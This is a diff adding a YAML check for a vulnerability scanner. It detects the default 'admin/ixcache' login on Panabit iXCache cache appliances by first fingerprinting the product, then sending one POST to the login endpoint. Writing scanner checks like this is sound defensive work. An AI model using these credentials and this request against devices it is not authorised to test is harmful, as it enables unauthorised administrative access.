@@ -1,0 +1,90 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3220
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /login/userverify.cgi
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: username=admin&password=ixcache
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: contains(GetRespBody(0), "iXCache")
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: iXCache
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: admin
+    Logic: and
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - weak-password
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: '[默认口令] Panabit iXCache 存在默认口令'
+    Description: |-
+      panabit缓存加速产品是一款基于派网公司自研的操作系统（PanaOS）上研发的内容缓存产品。iXCache依靠高稳定性、高可靠性两大特点，可缓存丰富的资源，目前支持Web视频、移动视频、Web音乐、移动音乐、软件下载、应用商店、游戏补丁等八大类资源的缓存。部署灵活、支持交换机镜像和Panabit牵引两种模式，满足不同级别的用户需求。Panabit iXCache 存在默认口令
+      默认口令探测：第 1 步识别产品（响应含「iXCache」），识别通过才发送第 2 步登录；使用语料记载的口令对单次登录，成功判定见规则。非爆破行为。
+      产品标识不在首页/登录页、登录响应特征变化或接口变更时漏报；响应回显登录名类判定在表单回显场景存在误报可能，命中后须人工复核。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: '- fofatitle="iXCache" - 特征'
+  en:
+    Name: Panabit Default Credential
+    Description: |-
+      Default-credential probe: step 1 fingerprints the product (the response must contain the product marker) and only then sends the single documented login; judged by the documented success signature. Not a brute force.
+      Misses when the marker is absent or the login response changes; username-echo judgments can false-positive on form echo — review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Panabit
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/pc0sdgk5q8mpzpy2
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
